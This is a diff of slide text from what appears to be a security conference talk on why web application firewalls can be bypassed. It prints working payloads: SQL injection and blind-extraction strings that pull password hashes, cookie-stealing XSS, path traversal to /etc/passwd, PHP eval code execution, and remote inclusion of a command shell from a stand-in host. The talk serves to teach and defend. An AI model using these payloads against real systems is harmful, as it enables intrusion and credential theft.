@@ -36,13 +36,13 @@ Web-application security statistics 2008 by WASC
 (Whitebox Sites %) - http://www.webappsec.org/projects/statistics/
 Methods to Reduce the Threats
 Directive approach
-• Software Development Life Cycle (SDLC); «paper 
+- Software Development Life Cycle (SDLC); «paper 
 security»; organization of high-level processes
 Detective approach
-• Black/white-box testing of functions; fuzzing; 
+- Black/white-box testing of functions; fuzzing; 
 static/dynamic/manual analysis of program code
 Preventive approach
-• Intrusion Detection/Prevention Systems (IDS/IPS), 
+- Intrusion Detection/Prevention Systems (IDS/IPS), 
 Web Application Firewall (WAF)
 What is WAF
 http://server/?id=6329&print=Y
@@ -66,29 +66,29 @@ Signature search
 ...
 Classification
 According to the behavior:
-• Bridge/Router
-• Reverse Proxy
-• Built-in
+- Bridge/Router
+- Reverse Proxy
+- Built-in
 According to the protection model:
-• Signature-based
-• Rule-based
+- Signature-based
+- Rule-based
 According to the response to a “bad” request:
-• Cleaning of dangerous data
-• Blocking the request
-• Blocking the attack source
+- Cleaning of dangerous data
+- Blocking the request
+- Blocking the attack source
 Methods to Bypass WAF
 Methods to Bypass WAF
 Fundamental technology limitations
-• Inability to protect a web-application from all possible 
+- Inability to protect a web-application from all possible 
 vulnerabilities
 General problems
-• When using universal WAF-filters, it is necessary to balance the 
+- When using universal WAF-filters, it is necessary to balance the 
 filter efficiency and minimization error responses, when valid 
 traffic is blocked
-• Processing of the traffic returned to a client
+- Processing of the traffic returned to a client
 Implementation Vulnerabilities
-• Normalization techniques
-• Application of new methods of web vulnerability exploitation  
+- Normalization techniques
+- Application of new methods of web vulnerability exploitation  
 (HTTP Parameter Pollution, HTTP Parameter Fragmentation, null-
 byte replacement, etc.)
 Weak Password Recovery Validation
@@ -102,31 +102,31 @@ WASC: http://projects.webappsec.org/SQL-Injection
 OWASP: http://www.owasp.org/index.php/SQL_Injection
 SQL Injection – Basic Concepts
 There are two types of SQL Injection
-• SQL Injection into a string parameter
+- SQL Injection into a string parameter
 Example: SELECT * from table where name = 'Name'
-• SQL Injection into a numeric parameter
+- SQL Injection into a numeric parameter
 Example: SELECT * from table where id = 123
 Exploitation of SQL Injection vulnerabilities is divided into classes 
 according to the DBMS type and injection conditions
-• A vulnerable request can get into Insert, Update, Delete, etc.
+- A vulnerable request can get into Insert, Update, Delete, etc.
 Example: UPDATE users SET pass = '1' where user = 't1' OR 1=1--'
-• Blind SQL Injection
+- Blind SQL Injection
 Example: select * from table where id = 1 AND 
 if((ascii(lower(substring((select 
 user()),$i,1))))!=$s,1,benchmark(2000000,md5(now())))
-• Exploitation features for various DBMSs
+- Exploitation features for various DBMSs
 Example: (MySQL): SELECT * from table where id = 1 union select 1,2,3
 Example: (PostgreSQL): SELECT * from table where id = 1; select 1,2,3
 Practice of Bypassing WAF: SQL Injection -
 Normalization
 Example (1) of a vulnerability in the function of request 
 normalization
-• The following request doesn’t allow anyone to conduct an attack
+- The following request doesn’t allow anyone to conduct an attack
 /?id=1+union+select+1,2,3/*
-• If there is a corresponding vulnerability in the WAF, this request 
+- If there is a corresponding vulnerability in the WAF, this request 
 will be successfully performed
 /?id=1/*union*/union/*select*/select+1,2,3/*
-• After being processed by WAF, the request will become
+- After being processed by WAF, the request will become
 index.php?id=1/*uni X on*/union/*sel X ect*/select+1,2,3/*
 The given example works in case of cleaning of dangerous 
 traffic, not in case of blocking the entire request or the 
@@ -134,13 +134,13 @@ attack source
 Practice of Bypassing WAF: SQL Injection -
 Normalization
 Example (2) of a vulnerability in the function of request normalization
-• Similarly, the following request doesn’t allow anyone to conduct an 
+- Similarly, the following request doesn’t allow anyone to conduct an 
 attack
 /?id=1+union+select+1,2,3/*
-• If there is a corresponding vulnerability in the WAF, this request will 
+- If there is a corresponding vulnerability in the WAF, this request will 
 be successfully performed
 /?id=1+un/**/ion+sel/**/ect+1,2,3--
-• The SQL request will become
+- The SQL request will become
 SELECT * from table where id =1 union select 1,2,3--
 Instead of construction /**/, any symbol sequence that WAF cuts off 
 can be used (e.g., #####, %00)
@@ -149,9 +149,9 @@ The given example works in case of excessive cleaning of incoming data
 Practice of Bypassing WAF: SQL Injection – HPP
 (example 1)
 Using HTTP Parameter Pollution (HPP)
-• The following request doesn’t allow anyone to conduct an attack
+- The following request doesn’t allow anyone to conduct an attack
 /?id=1;select+1,2,3+from+users+where+id=1--
-• This request will be successfully performed using HPP
+- This request will be successfully performed using HPP
 /?id=1;select+1&id=2,3+from+users+where+id=1--
 Successful conduction of an HPP attack bypassing WAF 
 depends on the environment of the application being 
@@ -228,35 +228,35 @@ par1=val1~~val2
 Practice of Bypassing WAF: SQL Injection – HPP
 (example 2)
 Using HTTP Parameter Pollution (HPP)
-• Vulnerable code
+- Vulnerable code
 SQL="select key from table where id="+Request.QueryString("id")
-• This request is successfully performed using the HPP technique
+- This request is successfully performed using the HPP technique
 /?id=1/**/union/*&id=*/select/*&id=*/pwd/*&id=*/from/*&i
 d=*/users
-• The SQL request becomes
+- The SQL request becomes
 select key from table where 
 id=1/**/union/*,*/select/*,*/pwd/*,*/from/*,*/users
 Lavakumar Kuppan, 
 http://lavakumar.com/Split_and_Join.pdf
 Practice of Bypassing WAF: SQL Injection – HPF
 Using HTTP Parameter Fragmentation (HPF)
-• Vulnerable code example
+- Vulnerable code example
 Query("select * from table where a=".$_GET['a']." and b=".$_GET['b']);
 Query("select * from table where a=".$_GET['a']." and b=".$_GET['b']." limit 
 ".$_GET['c']);
-• The following request doesn’t allow anyone to conduct an attack
+- The following request doesn’t allow anyone to conduct an attack
 /?a=1+union+select+1,2/*
-• These requests may be successfully performed using HPF
+- These requests may be successfully performed using HPF
 /?a=1+union/*&b=*/select+1,2
 /?a=1+union/*&b=*/select+1,pass/*&c=*/from+users--
-• The SQL requests become
+- The SQL requests become
 select * from table where a=1 union/* and b=*/select 1,2
 select * from table where a=1 union/* and b=*/select 1,pass/* limit */from users--
 http://www.webappsec.org/lists/websecurity/archive/2009-
 08/msg00080.html
 Practice of Bypassing WAF: Blind SQL Injection
 Using logical requests AND/OR
-• The following requests allow one to conduct a successful attack for many 
+- The following requests allow one to conduct a successful attack for many 
 WAFs
 /?id=1+OR+0x50=0x50
 /?id=1+and+ascii(lower(mid((select+pwd+from+users+limit+1,1),1,1)))=74
@@ -316,10 +316,10 @@ http://dev.mysql.com/doc/refman/5.0/en/string-comparison-
 functions.html
 Practice of Bypassing WAF: Blind SQL Injection
 Blind SQL Injection doesn’t always imply use of AND/OR!
-• Vulnerable code examples
+- Vulnerable code examples
 Query("select * from table where uid=".$_GET['uid']);
 Query("select * from table where card=".$_GET['card']);
-• Exploitation examples
+- Exploitation examples
 false: index.php?uid=strcmp(left((select+hash+from+users+limit+0,1),1),0x42)%2B112233
 false: index.php?uid=strcmp(left((select+hash+from+users+limit+0,1),1),0x61)%2B112233
 true: index.php?uid=strcmp(left((select+hash+from+users+limit+0,1),1),0x62)%2B112233
@@ -331,9 +331,9 @@ second hash character = A
 Practice of Bypassing WAF: SQL Injection – Signature 
 Bypass
 An example of signature bypass
-• The following request gets to WAF signature
+- The following request gets to WAF signature
 /?id=1+union+(select+1,2+from+users)
-• But sometimes, the signatures used can be bypassed
+- But sometimes, the signatures used can be bypassed
 /?id=1+union+(select+'xz'from+xxx)
 /?id=(1)union(select(1),mid(hash,1,32)from(users))
 /?id=1+union+(select'1',concat(login,hash)from+users)
@@ -366,13 +366,13 @@ And allows: /?id=(1);exec('sel'+'ect(1)'+',(xxx)from'+'yyy')
 Conclusions: Chapter I - SQL Injection
 An SQL Injection attack can successfully bypass the WAF
 and be conducted in all following cases:
-• Vulnerabilities in the functions of WAF request 
+- Vulnerabilities in the functions of WAF request 
 normalization
-• Application of HPP and HPF techniques
-• Bypassing filter rules (signatures)
-• Vulnerability exploitation by the method of blind SQL 
+- Application of HPP and HPF techniques
+- Bypassing filter rules (signatures)
+- Vulnerability exploitation by the method of blind SQL 
 Injection
-• Attacking the application operating logics (and/or)
+- Attacking the application operating logics (and/or)
 Practice of Bypassing WAF. Chapter II
 Cross-site Scripting (XSS)
 The Cheat Sheet: http://ha.ckers.org/xss.html
@@ -380,26 +380,26 @@ WASC: http://projects.webappsec.org/f/ScriptMapping_Release_26Nov2007.html
 OWASP: http://www.owasp.org/index.php/Cross-Site_Scripting
 Cross-Site Scripting – Basic Concepts
 There are two types Cross-Site Scripting (XSS):
-• persistent/stored
-• non-persistent/reflected
+- persistent/stored
+- non-persistent/reflected
 Cross-Site Scripting vulnerabilities typically occur in:
-• HTML tags
-• the body of JavaScript/VBScript/etc. (e.g. DOM-based)
-• HTML code
-• HTML tag parameters
-• Java
-• Flash
+- HTML tags
+- the body of JavaScript/VBScript/etc. (e.g. DOM-based)
+- HTML code
+- HTML tag parameters
+- Java
+- Flash
 Cross-Site Scripting is a client-side vulnerability
-• Microsoft Internet Explorer 8 XSS filter
-• Mozilla NoScript Firefox extension
+- Microsoft Internet Explorer 8 XSS filter
+- Mozilla NoScript Firefox extension
 General issues
-• Stored XSS
+- Stored XSS
 If an attacker managed to push XSS through the filter, WAF 
 wouldn’t be able to prevent the attack conduction
-• Reflected XSS in Javascript
+- Reflected XSS in Javascript
 Example: <script> ... setTimeout(\"writetitle()\",$_GET[xss]) ... </script>
 Exploitation: /?xss=500); alert(document.cookie);//
-• DOM-based XSS
+- DOM-based XSS
 Example: <script> ... eval($_GET[xss]); ... </script>
 Exploitation: /?xss=document.cookie
 Similar problems take place in the filters that protect 
@@ -407,7 +407,7 @@ systems from XSS at the client-side level (e.g., IE8)
 Methods to Bypass WAF – Cross-Site Scripting
 Practice of Bypassing WAF: Cross-Site Scripting
 XSS via request redirection
-• Vulnerable code:
+- Vulnerable code:
 …
 header('Location: '.$_GET['param']);
 …
@@ -415,9 +415,9 @@ As well as:
 …
 header('Refresh: 0; URL='.$_GET['param']);
 …
-• This request will not pass through the WAF:
+- This request will not pass through the WAF:
 /?param=javascript:alert(document.cookie)
-• This request will pass through the WAF and an XSS attack will be 
+- This request will pass through the WAF and an XSS attack will be 
 conducted in certain browsers (Opera, Safary, Chrom, etc.):
 /?param=data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3Njc
 mlwdD4=
@@ -438,9 +438,9 @@ http://www.blackhat.com/presentations/bh-usa-
 Conclusions: Chapter II - Cross-Site Scripting
 A Cross-Site Scripting attack can successfully bypass the 
 WAF and be conducted in all following cases:
-• Exploitation of DOM-based XSS
-• Using HPP and HPF techniques
-• Similarly to exploitation of SQL Injection vulnerabilities –
+- Exploitation of DOM-based XSS
+- Using HPP and HPF techniques
+- Similarly to exploitation of SQL Injection vulnerabilities –
 bypassing filter rules (signatures) and using vulnerabilities 
 in the functions of WAF request normalization
 Practice of Bypassing WAF. Chapter III
@@ -449,24 +449,24 @@ WASC: http://projects.webappsec.org/
 OWASP: http://www.owasp.org/index.php/
 Path Traversal, L/RFI– Basic concepts
 An example of Path Traversal Vulnerability
-• Program logics:
+- Program logics:
 <? include($_GET['file'].".txt") ; ?>
 index.php?file=myfile
-• Exploitation example:
+- Exploitation example:
 index.php?file=/../../../../../etc/passwd%00
 Risks represented by Local File Inclusion vulnerabilities
-• Functions include() and require() regard text as a part of program 
+- Functions include() and require() regard text as a part of program 
 code!
 Exploitation example:
 index.php?file=img/command_shell.jpg%00
 Appearance of Remote File Inclusion
-• If allow_url_fopen & allow_url_include are enabled, then:
+- If allow_url_fopen & allow_url_include are enabled, then:
 index.php?file=http://hacker.host/command_shell
 Practice of bypassing WAF: Path Traversal
 An example of Path Traversal vulnerability
-• Program logics:
+- Program logics:
 <? include("./files/".$_GET['file']) ; ?>
-• Vulnerability exploitation:
+- Vulnerability exploitation:
 /?id=/union%20select/../../../../../../../etc/passwd
 The request becomes:
 <? include("./files//uni X on%20sel X ect/../../../../../../../etc/passwd") ; ?>
@@ -478,9 +478,9 @@ Indeed, it isn’t always possible to bypass the signatures
 «../» and «..\», but is it always necessary?
 Example 1. Reading files in the directory one level higher than the 
 root
-• Program logics:
+- Program logics:
 <? include($_GET['file'].".txt") ; ?>
-• Vulnerability exploitation:
+- Vulnerability exploitation:
 /?file=secrets/admins.db/./.[N]/./.
 /?file=secrets/admins.db..[N]..
 The vulnerability is based on two features of PHP functions meant 
@@ -492,9 +492,9 @@ http://sla.ckers.org/forum/read.php?16,25706,25736#msg-25736;
 http://raz0r.name/articles/null-byte-alternative/
 Practice of bypassing WAF: Path Traversal and LFI
 Example 2. Execution of commands in server
-• Program logics:
+- Program logics:
 <? include($_GET['file'].".txt") ; ?>
-• Vulnerability exploitation:
+- Vulnerability exploitation:
 This request will pass through the WAF:
 /?file=data:,<?php eval($_REQUEST[cmd]);?>&cmd=phpinfo();
 This request will pass through the WAF:
@@ -509,29 +509,29 @@ valid requests!)
 Examples of valid requests in the logics of large web 
 resources:
 HTTP request redirection:
-• http://www.securitylab.ru/exturl.php?goto=http://ya.ru
-• http://rbc.ru/cgi-bin/redirect.cgi?http://top.rbc.ru
-• http://www.google.com/url?url=http://ya.ru
-• http://vkontakte.ru/away.php?to=http://ya.ru
+- http://www.securitylab.ru/exturl.php?goto=http://ya.ru
+- http://rbc.ru/cgi-bin/redirect.cgi?http://top.rbc.ru
+- http://www.google.com/url?url=http://ya.ru
+- http://vkontakte.ru/away.php?to=http://ya.ru
 ...
 An ordinary article in Wiki:
-• http://en.wikipedia.org/wiki/Http://www.google.com
+- http://en.wikipedia.org/wiki/Http://www.google.com
 Online translator:
-• http://translate.google.ru/translate?hl=en&sl=ru&u=http://ya.ru
+- http://translate.google.ru/translate?hl=en&sl=ru&u=http://ya.ru
 Conclusions: Chapter III - Path Traversal, L/RFI
 Path Traversal and L/RFI attacks can bypass the WAF 
 and be successfully conducted in all following cases:
-• Fundamental problems (RFI)
-• Similarly to the previous two chapters – bypassing filter 
+- Fundamental problems (RFI)
+- Similarly to the previous two chapters – bypassing filter 
 rules (signatures) and using vulnerabilities in the functions 
 of WAF request normalization
 Real-World Example, or Why the CC’09 was not Cracked
 ...and+if((ascii(lower(mid((select...
 Conclusions
 WAF is not the long-expected “silver bullet”
-• Because of its functional limitations, WAF is not able to protect a web 
+- Because of its functional limitations, WAF is not able to protect a web 
 application from all possible vulnerabilities
-• It is necessary to adapt WAF filters to the particular web application 
+- It is necessary to adapt WAF filters to the particular web application 
 being protected
 WAF doesn’t eliminate a vulnerability, it just partly screens the 
 attack vector
@@ -539,7 +539,7 @@ Conceptual problems of WAF – application of the signature
 principle (is behavioral analysis more promising?)
 WAF represents a useful tool in the context of implementation 
 of echelon protection of web-applications
-• Blocking the attack vector until a vendor patch is released that 
+- Blocking the attack vector until a vendor patch is released that 
 eliminates the vulnerability
 Thank you for your 
 attention!
